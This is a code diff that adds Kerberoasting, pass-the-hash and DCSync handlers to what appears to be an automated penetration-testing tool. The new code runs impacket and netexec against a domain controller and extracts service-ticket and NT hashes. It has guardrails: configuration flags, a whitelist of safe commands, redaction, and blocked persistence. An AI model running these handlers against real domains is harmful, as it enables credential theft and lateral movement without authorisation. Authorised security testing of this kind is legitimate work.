@@ -36,6 +36,9 @@ def execute(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         "exploit_run": exploit_run,
         "credential_validation": credential_validation,
         "lateral_exec": lateral_exec,
+        "kerberoast": kerberoast,
+        "pass_the_hash": pass_the_hash,
+        "dcsync": dcsync,
         "persistence": _persistence,
     }.get(intent.type)
     if handler is None:
@@ -341,12 +344,120 @@ def lateral_exec(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     return result
 
 
+def kerberoast(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    domain = intent.payload.get("domain")
+    username = intent.payload.get("username")
+    password = intent.payload.get("password")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    hashes = out / "kerberoast.txt"
+    cmd = Command(label="kerberoast", tool="impacket-getuserspns",
+                  argv=[f"{domain}/{username}:{password}", "-dc-ip", host, "-request",
+                        "-outputfile", str(hashes)],
+                  targets=[host], redact=[password],
+                  timeout=ctx.app.config.offensive.timeouts.get("kerberoast", 300))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(hashes, ctx.app.config.offensive.max_output_bytes)
+    found = re.findall(r"\$krb5tgs\$[^\s]+", text)
+    for h in found:
+        result.facts.append(IntentFact("kerberoast.hash",
+                                       {"hash": h, "domain": domain, "username": username}, "kerberoast"))
+        result.assets.append(AssetCandidate(
+            "hash", f"hash:tgs:{username}@{domain}",
+            {"hash": h, "kind": "tgs", "username": username, "domain": domain}, sensitive=True))
+    result.summary = f"Kerberoasting {host}: {len(found)} TGS hash(es)"
+    result.sensitive = True
+    result.artifacts = {"hashes": len(found), "results": hashes.name}
+    if not found:
+        result.limitations.append("no service tickets returned (the account may have no SPNs)")
+    return result
+
+
+def pass_the_hash(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_pass_the_hash:
+        return ToolOutcome(status="failed", summary="pass-the-hash is disabled by configuration",
+                           error="offensive.allow_pass_the_hash is false", limitations=["no lateral movement ran"])
+    command = intent.payload.get("command", "whoami")
+    if command not in SAFE_EXEC_COMMANDS:
+        raise IntentError(f"pass_the_hash only permits {', '.join(SAFE_EXEC_COMMANDS)}")
+    protocol = intent.payload.get("protocol", "smb")
+    username = intent.payload.get("username")
+    hash_value = intent.payload.get("hash")
+    domain = intent.payload.get("domain", "")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    argv = [protocol, host, "-u", username, "-H", hash_value, "-x", command]
+    if domain:
+        argv += ["-d", domain]
+    cmd = Command(label="pass_the_hash", tool="netexec", argv=argv, targets=[host],
+                  redact=[hash_value], timeout=ctx.app.config.offensive.timeouts.get("pass_the_hash", 180))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    value = {"intent_type": "pass_the_hash", "protocol": protocol, "host": host, "username": username,
+             "command": command, "output": _clip(text, 4000)}
+    result.facts.append(IntentFact("lateral.pth", value, "pass_the_hash"))
+    result.summary = f"{protocol} `{command}` on {host} as {username} (pass-the-hash)"
+    result.artifacts = {"protocol": protocol, "host": host, "command": command}
+    result.sensitive = True
+    return result
+
+
+def dcsync(intent: Intent, ctx: ToolContext) -> ToolOutcome:
+    if not ctx.app.config.offensive.allow_dcsync:
+        return ToolOutcome(status="failed", summary="DCSync is disabled by configuration",
+                           error="offensive.allow_dcsync is false", limitations=["no credentials replicated"])
+    domain = intent.payload.get("domain")
+    username = intent.payload.get("username")
+    password = intent.payload.get("password")
+    host = _bare_host(intent.target)
+    out = ctx.artifact_dir(intent)
+    dump = out / "secretsdump"
+    cmd = Command(label="dcsync", tool="impacket-secretsdump",
+                  argv=[f"{domain}/{username}:{password}@{host}", "-just-dc", "-outputfile", str(dump)],
+                  targets=[host], redact=[password],
+                  timeout=ctx.app.config.offensive.timeouts.get("dcsync", 300))
+    result = ctx.run(cmd, out_dir=out)
+    if not result.succeeded:
+        return result
+    text = ctx.read_text(result.stdout_path, 2_000_000) + "\n" + ctx.read_text(result.stderr_path, 500_000)
+    hashes = []
+    for m in re.finditer(r"^([^:\s]+):\d+:[A-Fa-f0-9]{32}:([A-Fa-f0-9]{32}):::", text, re.M):
+        user, nt = m.group(1), m.group(2)
+        hashes.append({"username": user, "nt": nt})
+        if nt.lower() != "31d6cfe0d16ae931b73c59d7e0c089c0":  # empty-password marker
+            result.assets.append(AssetCandidate(
+                "hash", f"hash:nt:{user}@{domain}",
+                {"hash": nt, "kind": "nt", "username": user, "domain": domain, "host": host}, sensitive=True))
+    result.facts.append(IntentFact("dcsync.hashes", {"count": len(hashes), "domain": domain}, "dcsync"))
+    result.summary = f"DCSync on {host}: {len(hashes)} account hash(es) replicated"
+    result.sensitive = True
+    result.artifacts = {"accounts": len(hashes), "dump": dump.name}
+    if not hashes:
+        result.limitations.append("no hashes returned (the account may lack DCSync rights)")
+    return result
+
+
 def _persistence(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     return ToolOutcome(status="failed", summary="persistence is not implemented and is never run",
                        error="persistence is blocked by policy", limitations=["no persistence mechanism exists"])
 
 
 # -- helpers -----------------------------------------------------------------
+def _bare_host(value: str) -> str:
+    if value.startswith("["):
+        end = value.find("]")
+        return value[1:end] if end >= 0 else value
+    if value.count(":") == 1:
+        host, port = value.rsplit(":", 1)
+        if port.isdigit():
+            return host
+    return value
+
+
 def _wordlist(ctx: ToolContext) -> Path:
     configured = ctx.app.config.offensive.wordlist
     if configured:
